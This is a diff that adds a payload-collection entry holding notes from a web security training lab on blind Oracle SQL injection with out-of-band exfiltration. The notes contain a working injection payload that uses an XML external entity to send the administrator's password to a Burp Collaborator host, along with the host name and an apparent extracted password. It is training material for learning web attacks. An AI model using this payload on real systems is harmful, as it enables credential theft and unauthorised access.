@@ -1,0 +1,18 @@
+id: wsa/sql-injection/lab-16/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-16/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-16/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 43fbb14f631cb339e655d474300f5c8478bbe5f3035ab60387f580b19635bc88
+ingest_hash: 172081c90ce2ee27795b285d2cc6f0b7d67e668ff7d93613153489352a434673
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab #16 - Blind SQL injection with out of band data exfiltration\n\nVulnerable parameter - tracking cookie\n\nEnd Goals:\n1) Exploit SQLi to output the password of the administrator user\n2) Login as the administrator user\n\nAnalysis:\nakyjt827n6zbq7z8zvtfg6bft6zwnl.burpcollaborator.net\n\n' || (SELECT extractvalue(xmltype('<?xml version=\"1.0\" encoding=\"UTF-8\"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM \"http://'||(SELECT password from users where username='administrator')||'.akyjt827n6zbq7z8zvtfg6bft6zwnl.burpcollaborator.net/\"> %remote;]>'),'/l') FROM dual)-- \n\n0fpkzao19uq428v3bbde"
